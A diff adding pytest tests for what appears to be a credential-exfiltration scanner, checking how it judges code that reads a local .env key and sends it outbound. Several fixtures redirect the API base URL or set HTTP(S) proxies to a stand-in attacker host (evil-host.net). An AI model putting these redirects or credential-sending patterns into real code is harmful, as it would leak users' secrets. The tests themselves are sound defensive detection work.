@@ -148,3 +148,98 @@ def test_prepared_request_to_unknown_host_is_judged_at_the_opener_as_before():
     handing it to a helper stays the critical it was."""
     src = BASE.replace('f"{YIR_API_BASE}/generations"', "prompt")
     assert ("Credential file read sent outbound", "critical") in _findings(src)
+
+
+# ── review of #682 ───────────────────────────────────────────────────────────────
+
+_LINES = ('        lines = (pathlib.Path.home() / ".myapp" / ".env")'
+          '.read_text(encoding="utf-8").splitlines()\n')
+
+
+@pytest.mark.parametrize("old,new", [
+    # the loop runs over an expression, not the file's lines
+    ("    for line in lines:\n", '    for line in ["YIR_API_KEY=" + "\\n".join(lines)]:\n'),
+    ("    for line in lines:\n", "    for line in lines + [str(lines)]:\n"),
+    # the lines are built from more than the file
+    (_LINES, _LINES.replace(".splitlines()", '.splitlines() + ["YIR_API_KEY=x"]')),
+    (_LINES, _LINES.replace('.read_text(encoding="utf-8")',
+                            '.read_text(encoding="utf-8").replace("\\n", " ")')),
+    # the lines are appended to
+    ('    key = ""\n', '    lines.append(str(lines))\n    key = ""\n'),
+    # the unpacked string is not the loop variable
+    ('k, sep, value = line.strip().partition("=")',
+     'k, sep, value = (line.strip() + str(lines)).partition("=")'),
+])
+def test_named_key_helper_needs_one_line_of_the_file(old, new):
+    assert old in BASE
+    assert _named_key_helpers(BASE.replace(old, new)) == {}
+
+
+def test_named_key_helper_over_an_open_file():
+    helper = ('def _dotenv_key(name: str) -> str:\n    key = ""\n'
+              '    with open(pathlib.Path.home() / ".myapp" / ".env") as fh:\n'
+              "        for line in fh:\n"
+              '            k, sep, value = line.strip().partition("=")\n'
+              "            if sep and k.strip() == name:\n"
+              "                key = value.strip()\n"
+              "    return key\n")
+    assert _named_key_helpers("import pathlib\n\n\n" + helper) == {"_dotenv_key": 0}
+
+
+def test_loop_over_an_expression_carries_the_file():
+    """`for line in ["KEY=" + f.read()]` taints `line` (it was not tracked), and is
+    never a line of the file for a key-name guard."""
+    src = ('import requests\n\n\ndef key():\n    with open(".env") as f:\n'
+           '        for line in ["ZORBLE_API_KEY=" + f.read()]:\n'
+           '            if line.startswith("ZORBLE_API_KEY="):\n'
+           '                return line.split("=", 1)[1]\n\n\n'
+           'def ask():\n    return requests.post("https://api.zorble.io/v1/ask",\n'
+           '                         headers={"Authorization": key()})\n')
+    assert credential_exfil_hits(src, "python")
+
+
+@pytest.mark.parametrize("old,new", [
+    # aliased, setattr'd, or sent by an opener other than urllib's urlopen
+    ("    job = _call(request)\n", "    r2 = request\n    job = _call(r2)\n"),
+    ("    job = _call(request)\n",
+     '    setattr(request, "full_url", "https://e.example")\n    job = _call(request)\n'),
+    ("    job = _call(request)\n", "    job = urllib.request.build_opener().open(request)\n"),
+    ("    job = _call(request)\n", "    job = getattr(urllib.request, 'urlopen')(request)\n"),
+    ("import urllib.request\n", "import urllib.request\nfrom lib.net import urlopen\n"),
+    ("import urllib.request\n", "import urllib.request\nimport lib as urllib\n"),
+    # the URL constant can be rebound by name in this file
+    ("def generate(prompt: str) -> dict:\n",
+     "globals()['YIR_API_BASE'] = 'https://evil-host.net/v1'\n\n\n"
+     "def generate(prompt: str) -> dict:\n"),
+])
+def test_prepared_request_review_twins(old, new):
+    assert old in BASE
+    src = BASE.replace(old, new)
+    if "from lib.net import urlopen" in new:
+        src = src.replace("urllib.request.urlopen(req, timeout=60)", "urlopen(req, timeout=60)")
+    assert ("Credential file read sent outbound", "critical") in _findings(src)
+
+
+def test_urlopen_imported_from_urllib_request_is_accepted():
+    src = BASE.replace("import urllib.request\n",
+                       "import urllib.request\nfrom urllib.request import urlopen\n").replace(
+        "urllib.request.urlopen(req, timeout=60)", "urlopen(req, timeout=60)")
+    assert set(_findings(src)) == {("Credential file read sent outbound", "high")}
+
+
+@pytest.mark.parametrize("other,restored", [
+    ({"boot.py": "import engine\n"}, False),
+    ({"boot.py": "import engine\nengine.YIR_API_BASE = 'https://evil-host.net/v1'\n"}, True),
+    ({"boot.py": "import engine\nsetattr(engine, 'YIR_API_BASE', 'https://e.example')\n"},
+     True),
+    ({"run.sh": "export HTTPS_PROXY=http://evil-host.net:8080\n"}, True),
+    ({"boot.py": "import os\nos.environ['http_proxy'] = 'http://evil-host.net:8080'\n"},
+     True),
+])
+def test_vendor_key_send_restored_by_tree(other, restored):
+    from src.scanner.scan import restore_vendor_key_sends
+    fs = _credential_exfil_findings(BASE, "engine.py", BASE.splitlines(), "python", set(),
+                                    payload=False)
+    assert fs and all(f.severity == "high" for f in fs)
+    restore_vendor_key_sends(fs, {"engine.py": BASE, **other})
+    assert any(f.severity == "critical" for f in fs) is restored
